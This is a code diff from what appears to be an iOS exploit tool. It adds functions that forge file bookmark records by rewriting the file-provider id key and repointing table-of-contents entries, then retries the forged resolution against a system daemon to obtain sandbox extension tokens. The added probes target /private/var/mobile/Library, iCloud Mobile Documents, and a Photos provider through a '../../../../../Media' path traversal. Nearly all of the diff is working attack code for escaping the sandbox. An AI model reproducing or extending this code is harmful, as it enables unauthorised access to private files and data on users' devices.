@@ -969,6 +969,58 @@ static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
     return outBM;
 }
 
+/// Minimal in-place forge: append the new record and repoint every TOC entry for
+/// `key` at it. RebuildWithKey re-serializes the whole body; this variant moves no
+/// existing byte, so a layout an OS parses strictly (0x1004/0x1005 arrays and all)
+/// stays exactly as the OS wrote it.
+static NSData *PatchKey(NSData *src, uint32_t key, NSData *rec,
+                        uint32_t newType, NSString **err) {
+    BOOL ok = YES;
+    uint32_t hdr = BMRead32(src, 12, &ok);
+    if (!ok || hdr < 16 || hdr > src.length) { if (err) *err = @"bad header"; return nil; }
+    if (BMKeyOffset(src, hdr, key) == UINT32_MAX) {
+        if (err) *err = [NSString stringWithFormat:@"key 0x%04x absent", key];
+        return nil;
+    }
+    if (!rec) { if (err) *err = @"no record"; return nil; }
+
+    NSMutableData *out = [src mutableCopy];
+    while (out.length % 4) { uint8_t z = 0; [out appendBytes:&z length:1]; }
+    uint32_t newOff = (uint32_t)(out.length - hdr);
+    uint32_t len = OSSwapHostToLittleInt32((uint32_t)rec.length);
+    uint32_t type = OSSwapHostToLittleInt32(newType);
+    [out appendBytes:&len length:4];
+    [out appendBytes:&type length:4];
+    [out appendData:rec];
+    while (out.length % 4) { uint8_t z = 0; [out appendBytes:&z length:1]; }
+
+    // Every key 0x2070 entry in every TOC table, not just the first one the lookup
+    // stops at. Duplicate copies must agree or the daemon may read the stale one.
+    uint32_t tocOff = BMRead32(src, hdr, &ok);
+    int guard = 0, patched = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t next  = BMRead32(src, t + 12, &ok);
+        uint32_t count = BMRead32(src, t + 16, &ok);
+        if (!ok || count > 256) { if (err) *err = @"bad TOC"; return nil; }
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t k = BMRead32(src, e, &ok);
+            if (!ok) { if (err) *err = @"bad TOC entry"; return nil; }
+            if (k == key) {
+                uint32_t v = OSSwapHostToLittleInt32(newOff);
+                [out replaceBytesInRange:NSMakeRange(e + 4, 4) withBytes:&v length:4];
+                patched++;
+            }
+        }
+        tocOff = next;
+    }
+    if (!patched) { if (err) *err = @"no TOC entry for key"; return nil; }
+    uint32_t total = OSSwapHostToLittleInt32((uint32_t)out.length);
+    [out replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
+    return out;
+}
+
 #pragma mark - record graph (TOC keys and array children)
 
 /// Record payload at any offset, TOC key or array child. Offsets are relative to the
@@ -1522,22 +1574,45 @@ static NSDictionary *ProbeProviderItem(NSString *prov, NSString *domain, NSStrin
                   @"error": [NSString stringWithFormat:@"no carrier: %@", carrierErr ?: @"?"] };
 
     NSString *fpid = FPIDMake(blob, prov, domain ?: @"", item);
+    // Keep the bookmark's own record type for 0x2070. It is 0x0101 on the builds
+    // tested so far, but an OS that stores the fp id as a different string type would
+    // refuse or crash on a forged record that changes it.
+    uint32_t recType = 0x0101;
+    BMRecordFor(bm, 0x2070, &recType);
     NSString *er = nil;
     NSData *forged = RebuildWithKey(bm, 0x2070,
-        [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &er);
+        [fpid dataUsingEncoding:NSUTF8StringEncoding], recType, NO, &er);
     if (!forged)
         return @{ @"state": @"error", @"error": er ?: @"bookmark rebuild failed", @"fpid": fpid };
 
     NSString *u = nil, *err = nil;
     NSData *sc = nil;
-    if (!HDResolveBookmark(forged, &u, &sc, 4.0, &err))
+    BOOL ok = HDResolveBookmark(forged, &u, &sc, 4.0, &err);
+    NSString *variant = @"rebuild";
+    if (!ok && gConnDead) {
+        // The daemon dropped the channel rather than answer. Retry the same fp id as
+        // a minimal TOC patch: iOS 15.8.4 resolves the untouched layout fine, so the
+        // re-serialization may be what it cannot parse.
+        NSData *patched = PatchKey(bm, 0x2070,
+            [fpid dataUsingEncoding:NSUTF8StringEncoding], recType, &er);
+        if (patched) {
+            NSDictionary *c = hd_connect();
+            if ([c[@"ok"] boolValue]) {
+                u = nil; err = nil; sc = nil;
+                ok = HDResolveBookmark(patched, &u, &sc, 6.0, &err);
+                variant = @"patch";
+            }
+        }
+    }
+    if (!ok)
         return @{ @"state": @"refused", @"error": err ?: @"resolve failed",
-                  @"fpid": fpid, @"url": u ?: @"" };
+                  @"fpid": fpid, @"url": u ?: @"", @"variant": variant };
     int64_t handle = ConsumeScope(sc);
     NSString *real = NormalizedPrivatePath(u);
     return @{ @"state": @"granted", @"path": real ?: @"", @"url": u ?: @"", @"fpid": fpid,
               @"tokenClass": TokenClass(sc), @"tokenBytes": @(sc.length),
-              @"handle": @(handle), @"tokenPreview": TokenPreview(sc) };
+              @"handle": @(handle), @"tokenPreview": TokenPreview(sc),
+              @"variant": variant };
 }
 
 #pragma mark - granting: M7C10 walk, fid, photos, plain
@@ -2981,6 +3056,45 @@ static NSArray<NSString *> *DaemonEntitlementStrings(NSString *path) {
     return set.count ? [[set allObjects] sortedArrayUsingSelector:@selector(compare:)] : @[];
 }
 
+/// Send one forged 0x2070 and report the reply. If the channel dies on the rebuilt
+/// bookmark, retry the same fp id as a minimal TOC patch on a fresh connection: that
+/// distinguishes "iOS 15 cannot parse our re-serialized layout" from "iOS 15 rejects
+/// the forged provider/item". A following daemon probe separates a crash-and-respawn
+/// from a plain refusal.
+static NSString *ForgeProbeLine(NSData *carrierBM, NSString *fpid, uint32_t recType) {
+    if (!gConn || gConnDead) hd_connect();
+    if (!gConn) return @"no connection";
+    NSData *payload = [fpid dataUsingEncoding:NSUTF8StringEncoding];
+    NSString *rebuildErr = nil;
+    NSData *forged = RebuildWithKey(carrierBM, 0x2070, payload, recType, NO, &rebuildErr);
+    if (!forged)
+        return [NSString stringWithFormat:@"rebuild failed: %@", rebuildErr ?: @"?"];
+    NSString *u = nil, *err = nil;
+    NSData *sc = nil;
+    if (HDResolveBookmark(forged, &u, &sc, 6.0, &err))
+        return [NSString stringWithFormat:@"rebuild ok, token %luB, url %@",
+                (unsigned long)sc.length, u ?: @"?"];
+    usleep(250 * 1000);        // let a peer-side invalidation land
+    BOOL dead = gConnDead;
+    NSString *line = [NSString stringWithFormat:@"rebuild %@%@", err ?: @"refused",
+                      dead ? @" [channel dead]" : @""];
+    if (!dead)
+        return [line stringByAppendingFormat:@" | daemon: %@", ProbeDirectResolve()];
+
+    NSData *patched = PatchKey(carrierBM, 0x2070, payload, recType, &rebuildErr);
+    if (!patched)
+        return [line stringByAppendingFormat:@" | patch failed: %@", rebuildErr ?: @"?"];
+    NSDictionary *c = hd_connect();
+    if (!gConn)
+        return [line stringByAppendingFormat:@" | reconnect: %@", c[@"error"] ?: @"failed"];
+    u = nil; err = nil; sc = nil;
+    if (HDResolveBookmark(patched, &u, &sc, 6.0, &err))
+        return [line stringByAppendingFormat:@" | patch ok, token %luB, url %@",
+                (unsigned long)sc.length, u ?: @"?"];
+    return [line stringByAppendingFormat:@" | patch %@%@ | daemon: %@",
+            err ?: @"refused", gConnDead ? @" [channel dead]" : @"", ProbeDirectResolve()];
+}
+
 /// One-shot report of every precondition the grant routes depend on. The UI shows
 /// these lines verbatim so a failure on a new iOS build says which step broke
 /// instead of the generic "grant failed".
@@ -3154,6 +3268,59 @@ NSDictionary *hd_diag(void) {
                           (unsigned long)blob.length, dom ?: @"-"]];
     } else {
         [lines addObject:[NSString stringWithFormat:@"carrier FAILED — %@", carrierErr ?: @"?"]];
+    }
+
+    // Forge isolation. iOS 15.8.4 invalidates the connection on the forged resolve, so
+    // run the same rebuild with four different payloads: identity (proves the rebuild
+    // itself), the LocalStorage inode, a provider-only swap, and the Photos traversal.
+    if (carrierOK) {
+        uint32_t recType = 0;
+        NSData *rec = BMRecordFor(bm, 0x2070, &recType);
+        NSString *origFPID = rec.length
+            ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+        [lines addObject:[NSString stringWithFormat:@"carrier fpid (type 0x%x) — %@",
+                          recType, origFPID ?: @"nil"]];
+
+        NSString *cprov = nil, *cdom = nil, *citem = nil;
+        NSRange comRange = origFPID.length
+            ? [origFPID rangeOfString:@"/com." options:0
+                               range:NSMakeRange(4, origFPID.length - 4)]
+            : NSMakeRange(NSNotFound, 0);
+        if (comRange.location != NSNotFound) {
+            NSArray<NSString *> *rp = [[origFPID substringFromIndex:comRange.location + 1]
+                                       componentsSeparatedByString:@"/"];
+            if (rp.count >= 3) {
+                cprov = rp[0];
+                cdom = rp[1];
+                citem = [[rp subarrayWithRange:NSMakeRange(2, rp.count - 2)]
+                         componentsJoinedByString:@"/"];
+            }
+        }
+
+        if (origFPID.length)
+            [lines addObject:[NSString stringWithFormat:@"forge identity — %@",
+                              ForgeProbeLine(bm, origFPID, recType)]];
+
+        // fid next: a Photos probe that the daemon rejects can wedge that provider, so
+        // the route the grant actually needs must run before the Photos experiments.
+        NSString *lib = @"/private/var/mobile/Library";
+        unsigned long long ino = 0;
+        struct stat lst = {0};
+        if (lstat(lib.fileSystemRepresentation, &lst) == 0) ino = (unsigned long long)lst.st_ino;
+        else if (SupportedPath(lib)) ino = WalkInode(lib);
+        if (ino)
+            [lines addObject:[NSString stringWithFormat:@"forge LocalStorage fid=0x%llx — %@",
+                              ino, ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.FileProvider.LocalStorage",
+                                                               @"", [NSString stringWithFormat:@"fid=%llu", ino]),
+                                                  recType)]];
+
+        if (cprov.length && citem.length)
+            [lines addObject:[NSString stringWithFormat:@"forge provider-only — %@",
+                              ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
+                                                           cdom ?: @"", citem), recType)]];
+        [lines addObject:[NSString stringWithFormat:@"forge photos Media — %@",
+                          ForgeProbeLine(bm, FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
+                                                       @"", @"../../../../../Media"), recType)]];
     }
 
     NSDictionary *grant = hd_grant(@"/private/var/mobile/Library/Mobile Documents");
